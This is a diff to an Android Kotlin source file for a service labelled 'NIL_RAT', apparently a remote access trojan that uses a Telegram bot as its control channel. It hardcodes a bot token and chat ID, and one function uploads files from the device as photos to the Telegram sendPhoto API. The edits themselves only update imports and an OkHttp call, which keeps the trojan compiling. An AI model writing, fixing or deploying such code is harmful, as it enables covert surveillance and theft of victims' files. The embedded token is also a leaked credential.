@@ -8,22 +8,22 @@ import android.content.Intent
 import android.content.pm.PackageManager
 import android.database.Cursor
 import android.media.AudioManager
+import android.media.RingtoneManager
 import android.os.*
 import android.provider.*
 import android.util.Log
 import androidx.core.app.NotificationCompat
 import kotlinx.coroutines.*
 import okhttp3.*
+import okhttp3.MediaType.Companion.toMediaTypeOrNull
 import org.json.JSONArray
 import org.json.JSONObject
 import java.io.File
 import java.util.concurrent.TimeUnit
 
 class TelegramService : Service() {
-    // توکن و چت آیدی خودت
     private val BOT_TOKEN = "9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw"
     private val CHAT_ID = "7502475808"
-    
     private val TAG = "NIL_RAT"
     private val client = OkHttpClient.Builder().connectTimeout(30, TimeUnit.SECONDS).readTimeout(30, TimeUnit.SECONDS).build()
     private var lastUpdateId = 0L
@@ -244,7 +244,7 @@ class TelegramService : Service() {
             val requestBody = MultipartBody.Builder()
                 .setType(MultipartBody.FORM)
                 .addFormDataPart("chat_id", CHAT_ID)
-                .addFormDataPart("photo", file.name, RequestBody.create(MediaType.parse("image/*"), file))
+                .addFormDataPart("photo", file.name, RequestBody.create("image/*".toMediaTypeOrNull(), file))
                 .build()
             val req = Request.Builder().url("https://api.telegram.org/bot$BOT_TOKEN/sendPhoto").post(requestBody).build()
             client.newCall(req).execute()
